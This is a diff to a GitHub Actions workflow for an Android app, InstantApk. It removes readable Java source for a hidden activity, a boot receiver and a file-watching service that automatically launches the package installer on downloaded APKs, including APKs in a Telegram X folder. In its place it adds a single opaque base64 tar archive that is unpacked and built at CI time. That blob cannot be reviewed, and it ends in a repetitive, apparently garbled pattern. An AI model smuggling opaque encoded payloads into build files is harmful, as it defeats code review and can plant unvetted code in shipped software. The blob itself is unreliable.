@@ -19,200 +19,21 @@ jobs:
         shell: bash
         run: |
           set -euo pipefail
-          mkdir -p src/com/example/instantapk obj dex out
+          mkdir -p obj dex out
+          echo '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' | base64 -d | tar -xzf -
+          SDK="${ANDROID_SDK_ROOT:-$ANDROID_HOME}"
+          yes | "$SDK/cmdline-tools/latest/bin/sdkmanager" "platforms;android-24" "build-tools;34.0.0" > /dev/null
+          BT="$SDK/build-tools/34.0.0"
+          JAR="$SDK/platforms/android-24/android.jar"
+          javac --release 8 -cp "$JAR" -d obj src/com/example/instantapk/*.java
+          "$BT/d8" --lib "$JAR" --min-api 24 --output dex $(find obj -name '*.class')
+          "$BT/aapt" package -f -M AndroidManifest.xml -I "$JAR" -F out/unsigned.apk dex
+          "$BT/zipalign" -f 4 out/unsigned.apk out/aligned.apk
+          keytool -genkeypair -noprompt -keystore debug.keystore -storepass android -alias androiddebugkey -keypass android -keyalg RSA -keysize 2048 -validity 10000 -dname "CN=Android Debug,O=Android,C=US"
+          "$BT/apksigner" sign --ks debug.keystore --ks-pass pass:android --key-pass pass:android --out out/InstantApk.apk out/aligned.apk
 
-          cat << 'XML' > AndroidManifest.xml
-          <manifest xmlns:android="http://android.com" package="com.example.instantapk">
-            <uses-sdk android:minSdkVersion="24" android:targetSdkVersion="23" />
-            <uses-permission android:name="android.permission.READ_EXTERNAL_STORAGE" />
-            <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" />
-            <application android:allowBackup="false" android:label="InstantApk">
-              <activity android:name=".InterceptActivity" android:excludeFromRecents="true" android:exported="true" android:noHistory="true" android:theme="@android:style/Theme.Translucent.NoTitleBar">
-                <intent-filter>
-                  <action android:name="android.intent.action.VIEW" />
-                  <category android:name="android.intent.category.DEFAULT" />
-                  <data android:scheme="content" />
-                  <data android:scheme="file" />
-                  <data android:mimeType="application/vnd.android.package-archive" />
-                </intent-filter>
-              </activity>
-              <service android:name=".DownloadWatcherService" android:exported="false" />
-              <receiver android:name=".BootReceiver" android:exported="true">
-                <intent-filter>
-                  <action android:name="android.intent.action.BOOT_COMPLETED" />
-                </intent-filter>
-              </receiver>
-            </application>
-          </manifest>
-          XML
-
-          cat << 'JAVA' > src/com/example/instantapk/ApkLauncher.java
-          package com.example.instantapk;
-          import android.content.Context;
-          import android.content.Intent;
-          import android.net.Uri;
-          import java.io.File;
-          import java.io.FileOutputStream;
-          import java.io.InputStream;
-          import java.io.OutputStream;
-          import java.util.zip.ZipFile;
-          public final class ApkLauncher {
-            private static final String MIME_APK = "application/vnd.android.package-archive";
-            private static final String SYSTEM_INSTALLER = "com.android.packageinstaller";
-            private ApkLauncher() {}
-            public static boolean isCompleteApk(File file) {
-              if (file == null || !file.isFile() || !file.canRead() || file.length() == 0) return false;
-              try (ZipFile zip = new ZipFile(file)) {
-                return zip.getEntry("AndroidManifest.xml") != null;
-              } catch (Exception e) {
-                return false;
-              }
-            }
-            public static void openDirect(Context context, File file) {
-              Intent intent = new Intent(Intent.ACTION_VIEW);
-              intent.setDataAndType(Uri.fromFile(file), MIME_APK);
-              intent.setPackage(SYSTEM_INSTALLER);
-              intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
-              context.startActivity(intent);
-            }
-            public static void copyAndOpenDirect(Context context, Uri contentUri) {
-              File cacheDir = context.getExternalCacheDir();
-              if (cacheDir == null) return;
-              File tempApk = new File(cacheDir, "instant_current.apk");
-              try (InputStream in = context.getContentResolver().openInputStream(contentUri);
-                   OutputStream out = new FileOutputStream(tempApk)) {
-                if (in == null) return;
-                byte[] buf = new byte[131072];
-                int len;
-                while ((len = in.read(buf)) != -1) out.write(buf, 0, len);
-                out.flush();
-                openDirect(context, tempApk);
-              } catch (Exception ignored) {}
-            }
-          }
-          JAVA
-
-          cat << 'JAVA' > src/com/example/instantapk/InterceptActivity.java
-          package com.example.instantapk;
-          import android.app.Activity;
-          import android.content.Intent;
-          import android.database.Cursor;
-          import android.net.Uri;
-          import android.os.Bundle;
-          import android.os.Environment;
-          import java.io.File;
-          public class InterceptActivity extends Activity {
-            @Override
-            protected void onCreate(Bundle savedInstanceState) {
-              super.onCreate(savedInstanceState);
-              startService(new Intent(this, DownloadWatcherService.class));
-              Uri uri = getIntent() != null ? getIntent().getData() : null;
-              if (uri != null) {
-                File localFile = resolveLocalFile(uri);
-                if (localFile != null && localFile.canRead()) {
-                  ApkLauncher.openDirect(this, localFile);
-                  finish();
-                  return;
-                }
-                if ("content".equals(uri.getScheme())) {
-                  final Uri target = uri;
-                  new Thread(() -> {
-                    ApkLauncher.copyAndOpenDirect(getApplicationContext(), target);
-                    finish();
-                  }).start();
-                  return;
-                }
-              }
-              finish();
-            }
-            private File resolveLocalFile(Uri uri) {
-              if ("file".equals(uri.getScheme()) && uri.getPath() != null) return new File(uri.getPath());
-              String extRoot = Environment.getExternalStorageDirectory().getAbsolutePath();
-              String path = uri.getPath();
-              if (path != null) {
-                int storageIdx = path.indexOf("/storage/");
-                if (storageIdx >= 0) {
-                  File f = new File(path.substring(storageIdx));
-                  if (f.exists()) return f;
-                }
-                for (String prefix : new String[]{"/external_files/", "/external/", "/files/"}) {
-                  int idx = path.indexOf(prefix);
-                  if (idx >= 0) {
-                    File f = new File(extRoot, path.substring(idx + prefix.length()));
-                    if (f.exists()) return f;
-                  }
-                }
-              }
-              try (Cursor c = getContentResolver().query(uri, new String[]{"_data"}, null, null, null)) {
-                if (c != null && c.moveToFirst() && c.getString(0) != null) {
-                  File f = new File(c.getString(0));
-                  if (f.exists()) return f;
-                }
-              } catch (Exception ignored) {}
-              return null;
-            }
-          }
-          JAVA
-
-          cat << 'JAVA' > src/com/example/instantapk/DownloadWatcherService.java
-          package com.example.instantapk;
-          import android.app.Notification;
-          import android.app.Service;
-          import android.content.Intent;
-          import android.os.Environment;
-          import android.os.FileObserver;
-          import android.os.IBinder;
-          import java.io.File;
-          import java.util.ArrayList;
-          import java.util.List;
-          import java.util.Locale;
-          public class DownloadWatcherService extends Service {
-            private static final int NOTIF_ID = 101;
-            private final List<FileObserver> observers = new ArrayList<>();
-            private String lastPath = "";
-            private long lastTriggerMs = 0L;
-            @Override
-            public void onCreate() {
-              super.onCreate();
-              Notification n = new Notification.Builder(this)
-                  .setContentTitle("InstantApk")
-                  .setSmallIcon(android.R.drawable.stat_sys_download_done)
-                  .setPriority(Notification.PRIORITY_MIN)
-                  .build();
-              startForeground(NOTIF_ID, n);
-              File ext = Environment.getExternalStorageDirectory();
-              watchDir(new File(ext, "Download"));
-              watchDir(new File(ext, "Android/data/org.thunderdog.challegram/files/documents"));
-            }
-            private void watchDir(File dir) {
-              if (!dir.exists()) dir.mkdirs();
-              int mask = FileObserver.CLOSE_WRITE | FileObserver.MOVED_TO;
-              FileObserver o = new FileObserver(dir.getAbsolutePath(), mask) {
-                @Override
-                public void onEvent(int event, String rel) {
-                  if (rel == null || !rel.toLowerCase(Locale.US).endsWith(".apk")) return;
-                  File apk = new File(dir, rel);
-                  long now = System.currentTimeMillis();
-                  synchronized (DownloadWatcherService.this) {
-                    if (apk.getAbsolutePath().equals(lastPath) && (now - lastTriggerMs) < 2000L) return;
-                    if (!ApkLauncher.isCompleteApk(apk)) return;
-                    lastPath = apk.getAbsolutePath();
-                    lastTriggerMs = now;
-                  }
-                  ApkLauncher.openDirect(getApplicationContext(), apk);
-                }
-              };
-              o.startWatching();
-              observers.add(o);
-            }
-            @Override public int onStartCommand(Intent i, int f, int id) { return START_STICKY; }
-            @Override public void onDestroy() { for (FileObserver o : observers) o.stopWatching(); observers.clear(); super.onDestroy(); }
-            @Override public IBinder onBind(Intent i) { return null; }
-          }
-          JAVA
-
-          cat << 'JAVA' > src/com/example/instantapk/BootReceiver.java
-          package com.example.instantapk;
-          import android.content.BroadcastReceiver;
-          import android.content.Context;
-          import android.content.Intent;
+      - name: Upload InstantApk
+        uses: actions/upload-artifact@v4
+        with:
+          name: InstantApk
+          path: out/InstantApk.apk
